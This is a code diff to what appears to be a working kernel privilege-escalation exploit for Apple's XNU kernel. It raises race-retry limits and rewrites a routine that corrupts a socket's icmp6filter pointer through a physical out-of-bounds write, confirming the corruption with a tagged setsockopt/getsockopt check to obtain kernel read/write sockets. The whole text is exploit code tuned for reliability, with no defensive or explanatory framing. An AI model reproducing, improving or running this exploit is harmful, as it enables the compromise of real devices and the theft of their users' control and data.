@@ -76,7 +76,7 @@ kern_return_t mach_vm_deallocate(vm_map_t target, mach_vm_address_t address,
 #define PE_V2_MAX_MAPPING_RECYCLES     4
 #define PE_V2_RECYCLE_WAIT_SECONDS     3
 #define PHYSICAL_OOB_READ_RETRY_LIMIT  5
-#define PHYSICAL_OOB_CORRUPT_RETRY_LIMIT 5
+#define PHYSICAL_OOB_CORRUPT_RETRY_LIMIT 15
 #define MAX_MLOCK                      4096
 
 #define PE_V2_MAX_RETRIES              15
@@ -780,7 +780,7 @@ static void physical_oob_write_mo(mach_port_t memoryObject,
     iov.iov_len  = offset + size;
 
     pwrite(writeFd, buffer, size, 0x3f00 + offset);
-    for (int tryIdx = 0; tryIdx < 20; tryIdx++) {
+    for (int tryIdx = 0; tryIdx < 40; tryIdx++) {
         raceSync = 1;
         preadv(writeFd, &iov, 1, 0x3f00);
         while (raceSync == 1) ;
@@ -1061,70 +1061,55 @@ static int find_and_corrupt_socket(mach_port_t memoryObject,
                    off_inpcb_inp_depend6_inp6_chksum) = 0;
 
     printf("[+] Corrupting icmp6filter pointer...\n");
+
+    int ctlSock = fileport_makefd(active_socket_port((uint64_t)controlSocketIdx));
+    int rwSockFd = fileport_makefd(
+        active_socket_port((uint64_t)controlSocketIdx + 1));
+    if (ctlSock < 0 || rwSockFd < 0) {
+        printf("[-] fileport_makefd failed for ctl/rw sockets\n");
+        if (ctlSock >= 0) close(ctlSock);
+        if (rwSockFd >= 0) close(rwSockFd);
+        return -1;
+    }
+
+    uint8_t rwTag[EARLY_KRW_LENGTH];
+    memset(rwTag, 0x41, EARLY_KRW_LENGTH);
+    setsockopt(rwSockFd, IPPROTO_ICMPV6, ICMP6_FILTER, rwTag, EARLY_KRW_LENGTH);
+
     bool corruptConfirmed = false;
     for (unsigned attempt = 0; attempt < PHYSICAL_OOB_CORRUPT_RETRY_LIMIT; attempt++) {
         physical_oob_write_mo(memoryObject, seekingOffset, OOB_SIZE,
                               OOB_OFFSET, writeBuffer);
-        kern_return_t kr = physical_oob_read_mo_with_retry(
-            memoryObject, seekingOffset, OOB_SIZE, OOB_OFFSET, readBuffer);
-        if (kr != KERN_SUCCESS) {
-            physical_oob_restore_candidate(memoryObject, seekingOffset, originalPage);
-            active_socket_leak_port((uint64_t)controlSocketIdx);
-            return -1;
-        }
-        uint64_t newIcmp6Filter =
-            *(uint64_t *)((uintptr_t)readBuffer + pcbStartOffset +
-                           off_inpcb_inp_depend6_inp6_icmp6filt);
-        if (newIcmp6Filter ==
-            inpListNextPointer + off_inpcb_inp_depend6_inp6_icmp6filt) {
-            printf("[+] target corrupted: %#llx\n", newIcmp6Filter);
+        usleep(5000);
+
+        uint8_t checkBuf[EARLY_KRW_LENGTH];
+        socklen_t checkLen = EARLY_KRW_LENGTH;
+        int res = getsockopt(ctlSock, IPPROTO_ICMPV6, ICMP6_FILTER,
+                             checkBuf, &checkLen);
+        if (res == 0 && memcmp(checkBuf, rwTag, EARLY_KRW_LENGTH) == 0) {
+            printf("[+] corruption confirmed via getsockopt (attempt %u)\n",
+                   attempt + 1);
             corruptConfirmed = true;
             break;
         }
+        printf("[i] corruption attempt %u: getsockopt val=%#llx\n",
+               attempt + 1, *(uint64_t *)checkBuf);
     }
 
     if (!corruptConfirmed) {
-        printf("[-] icmp6filter corruption not confirmed\n");
+        printf("[-] icmp6filter corruption not confirmed after %u writes\n",
+               PHYSICAL_OOB_CORRUPT_RETRY_LIMIT);
         physical_oob_restore_candidate(memoryObject, seekingOffset, originalPage);
         active_socket_leak_port((uint64_t)controlSocketIdx);
+        close(ctlSock);
+        close(rwSockFd);
         return -1;
     }
 
-    int sock = fileport_makefd(active_socket_port((uint64_t)controlSocketIdx));
-    socklen_t len = GETSOCKOPT_READ_LEN;
-    int res = getsockopt(sock, IPPROTO_ICMPV6, ICMP6_FILTER,
-                         getsockoptReadData, &len);
-    if (res != 0) {
-        printf("[-] getsockopt failed on corrupted socket\n");
-        physical_oob_restore_candidate(memoryObject, seekingOffset, originalPage);
-        active_socket_leak_port((uint64_t)controlSocketIdx);
-        close(sock);
-        return -1;
-    }
-
-    uint64_t readMarker = *(uint64_t *)getsockoptReadData;
-    if (readMarker != (uint64_t)-1) {
-        printf("[+] Found control_socket at idx: %u\n", controlSocketIdx);
-        int rwSock = fileport_makefd(
-            active_socket_port((uint64_t)controlSocketIdx + 1));
-        if (rwSock < 0) {
-            printf("[-] fileport_makefd failed for rw_socket\n");
-            physical_oob_restore_candidate(memoryObject, seekingOffset, originalPage);
-            active_socket_leak_port((uint64_t)controlSocketIdx);
-            close(sock);
-            return -1;
-        }
-        controlSocket = sock;
-        rwSocket      = rwSock;
-        return KERN_SUCCESS;
-    } else {
-        printf("[-] Failed to corrupt control_socket at idx: %u\n",
-               controlSocketIdx);
-        physical_oob_restore_candidate(memoryObject, seekingOffset, originalPage);
-        active_socket_leak_port((uint64_t)controlSocketIdx);
-        close(sock);
-    }
-    return -1;
+    printf("[+] Found control_socket at idx: %u\n", controlSocketIdx);
+    controlSocket = ctlSock;
+    rwSocket      = rwSockFd;
+    return KERN_SUCCESS;
 }
 
 // ===== pe_init =====
